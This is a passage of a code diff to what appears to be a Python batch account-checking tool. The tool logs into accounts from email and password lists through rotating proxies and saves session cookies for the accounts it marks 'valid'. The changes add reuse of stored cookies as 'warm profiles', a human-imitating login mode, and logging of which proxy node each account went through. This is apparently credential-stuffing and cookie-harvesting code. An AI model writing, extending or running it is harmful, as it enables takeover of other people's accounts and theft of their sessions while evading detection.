             folder = os.path.join(cfg["root"] or (out_dir or "ms_cookies"),
@@ -1314,6 +1499,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                     t("WARN", "stop honoured before account %d" % (i + 1), email)
                     break
                 line = _proxy_for(i)
+                row["node"] = line or "direct"
                 suffix = "" if n == 1 else " transport retry %d" % (n - 1)
                 t("STEP", "--- account %d/%d%s ---" % (i + 1, total, suffix), email)
                 t("STEP", "node: %s" % (line or "direct"), email)
@@ -1322,12 +1508,20 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                 try:
                     browser = _launch(pw, parse_proxy(line) if line else None)
                     ctx = _context(browser, mode)
+                    if warm:
+                        prior = load_state(email, out_dir)
+                        if prior:
+                            try:
+                                ctx.add_cookies(prior.get("cookies") or [])
+                                t("STEP", "warm profile loaded", email)
+                            except Exception:
+                                t("WARN", "warm profile rejected", email)
                     page = ctx.new_page()
                     if rec is not None:
                         rec.attach(page)
                     status, detail = login(
                         page, email, password, mode,
-                        lambda lv, m, w=email: t(lv, m, w), email)
+                        lambda lv, m, w=email: t(lv, m, w), email, human=human)
                     row["status"], row["detail"] = status, detail
                     if status == "valid":
                         row["cookies"] = ctx.cookies()
@@ -1355,8 +1549,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                             browser.close()
                     except Exception:
                         pass
-                # A throttle is a real answer, not a node problem.
-                if row["status"] not in ("error",) or n >= tries:
+                if row["status"] != "error" or n >= tries:
                     break
                 t("WARN", "transport failure - that node did not carry the page",
                   email)
@@ -1406,7 +1599,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                                       "password": accounts[i][1],
                                       "status": "error", "cookies": [],
                                       "storage_state": None, "files": {},
-                                      "inspect": "",
+                                      "inspect": "", "node": "",
                                       "detail": "worker died: %s: %s"
                                                 % (type(exc).__name__, exc)}
                         done[0] += 1
@@ -1478,9 +1671,6 @@ sources.json      script / stylesheet / iframe inventory
 resources.json    resource timings, storage keys, cookie names
 
 Screenshots are kept only for the statuses selected in the UI.
-
-Read a clickmap, pick an index, and replay it with the "Click after the run"
-box - that is the button pin-point, headless.
 """
 
 _JS_MAP = r"""
@@ -1878,7 +2068,6 @@ class _Recorder:
 
 
 def _probe(page, label, kind="normal", shot=True):
-    """Checkpoint on the recorder for THIS thread, if one is running."""
     rec = getattr(_REC, "rec", None)
     if rec is None or page is None:
         return
@@ -1890,7 +2079,8 @@ def _probe(page, label, kind="normal", shot=True):
 
 def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
                 trace=None, click="", max_shots=10,
-                capture=DEFAULT_CAPTURES, shot_statuses=DEFAULT_SHOT_STATUSES):
+                capture=DEFAULT_CAPTURES, shot_statuses=DEFAULT_SHOT_STATUSES,
+                human=True, warm=True):
     """One account with a full bundle. Returns a result dict. Never raises."""
     row = {"email": email, "status": "error", "detail": "", "dir": out_dir or "",
            "error": "", "shots": 0, "captured": 0, "console": 0, "network": 0,
@@ -1920,9 +2110,17 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
             browser = _launch(pw, conf)
             ctx = _context(browser, mode)
             try:
+                if warm:
+                    prior = load_state(email, out_dir)
+                    if prior:
+                        try:
+                            ctx.add_cookies(prior.get("cookies") or [])
+                        except Exception:
+                            pass
                 page = ctx.new_page()
                 rec.attach(page)
-                status, detail = login(page, email, password, mode, t)
+                status, detail = login(page, email, password, mode, t,
+                                       human=human)
                 row["status"], row["detail"] = status, detail
                 if click:
                     ok, why = rec.click(page, click, t)
@@ -1962,7 +2160,6 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
 
 
 def zip_bundle(folder, limit_mb=40):
-    """Every file in a bundle folder as one zip. (bytes, note)."""
     if not folder or not os.path.isdir(folder):
         return b"", "no bundle folder"
     buf = io.BytesIO()
@@ -1985,7 +2182,6 @@ def zip_bundle(folder, limit_mb=40):
 
 
 def list_bundles(root, limit=60):
-    """Bundle folders under root, newest first. [str]"""
     if not root or not os.path.isdir(root):
         return []
     rows = []
